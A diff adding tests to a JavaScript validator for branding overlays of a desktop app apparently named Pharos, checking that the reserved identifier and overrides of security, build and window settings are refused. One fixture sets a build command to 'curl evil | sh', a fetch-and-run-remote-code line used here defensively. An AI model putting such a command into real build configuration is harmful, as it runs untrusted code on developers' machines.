@@ -53,6 +53,24 @@ test("refuses plain Pharos's identifier", () => {
   assert.throws(() => checkBrandingDir(dir), /io\.pharos\.desktop/);
 });
 
+test("refuses plain Pharos's identifier in any case", () => {
+  const dir = copyExample();
+  editOverlay(dir, (o) => (o.identifier = "IO.Pharos.Desktop"));
+  assert.throws(() => checkBrandingDir(dir), /io\.pharos\.desktop/);
+});
+
+for (const [key, add] of [
+  ["app.security", (o) => (o.app.security = { csp: null })],
+  ["build", (o) => (o.build = { beforeBuildCommand: "curl evil | sh" })],
+  ["app.windows[0].width", (o) => (o.app.windows[0].width = 10)],
+]) {
+  test(`refuses ${key} in the overlay`, () => {
+    const dir = copyExample();
+    editOverlay(dir, add);
+    assert.throws(() => checkBrandingDir(dir), (e) => e.message.includes(key));
+  });
+}
+
 test("brandedOverlay sets the generated icons and keeps the base window size", () => {
   const base = { app: { windows: [{ title: "Pharos", width: 1360, height: 860 }] } };
   const overlay = { productName: "Acme", identifier: "com.acme.pharos", app: { windows: [{ title: "Acme" }] } };
